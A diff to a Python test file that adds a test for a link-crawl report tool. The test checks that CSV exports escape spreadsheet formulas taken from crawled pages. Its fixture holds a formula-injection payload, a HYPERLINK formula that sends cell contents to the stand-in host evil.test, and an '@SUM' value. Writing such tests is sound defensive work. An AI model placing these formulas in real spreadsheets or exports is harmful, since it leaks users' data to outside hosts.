@@ -93,3 +93,28 @@ def test_report_aggregates_by_host_template_component(tmp_path, monkeypatch):
     f = ha.findings(db, "RUN7", ha.policy_for(site))
     assert {(r, h) for _, r, h, _, _ in f} == {("ENV_URL_QA", "bmqa.bajajfinserv.in"), ("ENV_URL_UAT", "bmuat.bajajfinserv.in"),
                                               ("ENV_URL_DEV", "staging.bajajfinserv.in")}
+
+
+def test_non_domain_csv_neutralises_formula_text_from_crawled_pages(tmp_path, monkeypatch):
+    """SEC-1B (SEC-03): the raw link address and the page type come from the crawled site, so a page author can make
+    them a spreadsheet formula. data/Non_Domain_URLs.csv keeps them as text: a leading apostrophe; nothing else changes."""
+    import csv
+    from qc6.settings import settings
+    monkeypatch.setattr(settings, "data_dir", str(tmp_path))
+    os.makedirs(tmp_path / "runs" / "7")
+    db = str(tmp_path / "runs" / "7" / "coverage.db")
+    _db(db)
+    evil = '=HYPERLINK("http://evil.test/?d="&A1,"Open")'
+    c = sqlite3.connect(db)
+    c.execute("UPDATE on_page_link_relationships SET found_url = ? WHERE source_page_url = ? AND found_url_type = 'CANONICAL'",
+              (evil, "https://www.bajajfinserv.in/pdp/1"))
+    c.execute("UPDATE on_page_source_pages SET page_type = '@SUM(1+1)' WHERE source_page_url = ?", ("https://www.bajajfinserv.in/pdp/1",))
+    c.commit()
+    c.close()
+    ha.write_report(7, {"primary_host": "www.bajajfinserv.in", "settings": {}}, {}, str(tmp_path / "nd.xlsx"),
+                    csv_path=str(tmp_path / "nd.csv"))
+    rows = list(csv.reader(open(tmp_path / "nd.csv", encoding="utf-8-sig", newline="")))
+    uat = next(r for r in rows[1:] if r[8] == "UAT")
+    assert uat[4] == "'" + evil and uat[1] == "'@SUM(1+1)", uat
+    assert uat[5] == "http://bmuat.bajajfinserv.in/p/1" and uat[0] == "https://www.bajajfinserv.in/pdp/1"   # URLs unchanged
+    assert not any(cell[:1] in "=+-@\t\r\n" for r in rows for cell in r if cell), rows
